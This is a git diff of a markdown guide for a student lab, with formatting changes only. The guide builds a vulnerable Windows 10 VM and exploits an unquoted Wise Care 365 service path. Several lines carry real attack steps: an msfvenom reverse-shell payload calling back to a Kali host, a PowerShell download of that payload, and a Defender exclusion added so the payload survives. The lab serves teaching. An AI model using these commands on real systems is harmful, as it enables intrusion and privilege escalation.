@@ -22,7 +22,7 @@ Now that the security has been turned off, create a base level user account by r
 
 This is the vulnerable user level account the attackers will remote into. (Students have already cracked Gandalf's account in a previous lab.)
 
-For the next step of setting up the vulnerable server you will actually need to make the attacker server before you can proceed. Create, setup, and network a Kali VM. Open a console as root, navigate to the directory "/var/www/html" and run the command:
+For the next step of setting up the vulnerable server you will actually need to make the attacker server before you can proceed. Create, setup, and network a Kali VM. Open a console as root, navigate to the directory `"/var/www/html"` and run the command:
 
 `msfvenom -p windows/x64/shell_reverse_tcp LHOST=(Kali VM's IP address) LPORT=1337 -f exe -o Wise.exe`
 
@@ -32,13 +32,13 @@ By creating the payload in this directory it can be downloaded onto the windows 
 
 `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://(Kali Box's IP Address)/Wise.exe','C:\Program Files (x86)\Wise\Wise.exe')"`
 
-Back in the Windows Security App, scroll further down on the Virus & threat protection settings page until you get to Exclusions. Select "Add or remove exclusions" then "+ Add an exclusion" and navigate to "C:\Program Files (x86)\Wise\" and select Wise.exe. Now Windows security will not automatically delete this file when the attacker tries to put it on the Windows 10 box. Manually delete Wise.exe so it will not be there when the attacker attempts this exploit.
+Back in the Windows Security App, scroll further down on the Virus & threat protection settings page until you get to Exclusions. Select "Add or remove exclusions" then "+ Add an exclusion" and navigate to `"C:\Program Files (x86)\Wise\"` and select Wise.exe. Now Windows security will not automatically delete this file when the attacker tries to put it on the Windows 10 box. Manually delete Wise.exe so it will not be there when the attacker attempts this exploit.
 
 Lastly, the gandalf user account will need to have permissions for remote shutdown. To enable this press the windows key + r to open run aned enter:
 
 `secpol.msc`
 
-This will open Local Security Policies. Expand the local policies folder and open the User Rights Assignment folder. Scroll through to find the policy "force shutdown from a remote system". Select this policy and add a user. Enter PRANCING-PONY\gandalf and hit ok. Restart the Windows 10 server and the gandalf user account will now be able to remotely restart it.
+This will open Local Security Policies. Expand the local policies folder and open the User Rights Assignment folder. Scroll through to find the policy "force shutdown from a remote system". Select this policy and add a user. Enter `PRANCING-PONY\gandalf` and hit ok. Restart the Windows 10 server and the gandalf user account will now be able to remotely restart it.
 
 ## Exploitation Steps
 
@@ -72,9 +72,9 @@ Now that the write access folder has been located, check what the contents of th
 
 This should return with the contents of the `"\Wise"` folder which should be another folder `"\Wise Care 365"`
 
-In order for the unquoted service path to execute our payload, the payload will need to be called Wise.exe because it will check for the `"\Wise Care 365"` folder but then find Wise the executable first and run it.
+In order for the unquoted service path to execute our payload, the payload will need to be called `Wise.exe` because it will check for the `"\Wise Care 365"` folder but then find Wise the executable first and run it.
 
-Open a new Kali console as root, navigate to the directory "/var/www/html" and run the command:
+Open a new Kali console as root, navigate to the directory `"/var/www/html"` and run the command:
 
 `msfvenom -p windows/x64/shell_reverse_tcp LHOST=(Kali VM's IP address) LPORT=1337 -f exe -o Wise.exe`
 
